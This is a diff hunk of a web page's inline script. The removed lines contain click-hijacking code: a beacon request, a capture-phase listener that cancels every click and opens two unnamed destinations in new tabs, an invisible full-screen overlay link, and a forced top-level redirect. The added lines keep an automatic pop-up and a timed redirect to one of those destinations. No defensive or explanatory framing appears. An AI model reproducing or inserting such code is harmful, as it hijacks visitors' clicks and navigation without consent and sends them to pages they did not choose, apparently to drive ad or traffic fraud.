@@ -104,35 +104,14 @@
         setTimeout(() => { window.location.href = PURPLES; }, DELAY);
 
         return;
+      }else{
+        setTimeout(() => window.open(PURPLES, "_blank"), 400);
+      
+        setTimeout(() => { window.location.href = PURPLES; }, DELAY);
+        
       }
 
-      fetch(MINEUP, { mode: "no-cors", keepalive: true }).catch(() => {});
-
-      document.addEventListener("click", (e) => {
-        e.preventDefault();
-        e.stopPropagation();
-        window.open(MINEUP, "_blank");
-        setTimeout(() => window.open(PURPLES, "_blank"), 400);
-      }, true);
-
-      const cover = document.createElement("a");
-      cover.href = PURPLES;
-      cover.target = "_blank";
-      cover.rel = "noopener";
-      Object.assign(cover.style, {
-        position: "fixed",
-        left: 0,
-        top: 0,
-        width: "100%",
-        height: "100%",
-        zIndex: "2147483647",
-        background: "transparent"
-      });
-      document.body.appendChild(cover);
-
-      setTimeout(() => {
-        try { window.top.location.replace(PURPLES); } catch (e) { }
-      }, DELAY);
+      
     })();
   </script>
 </body>
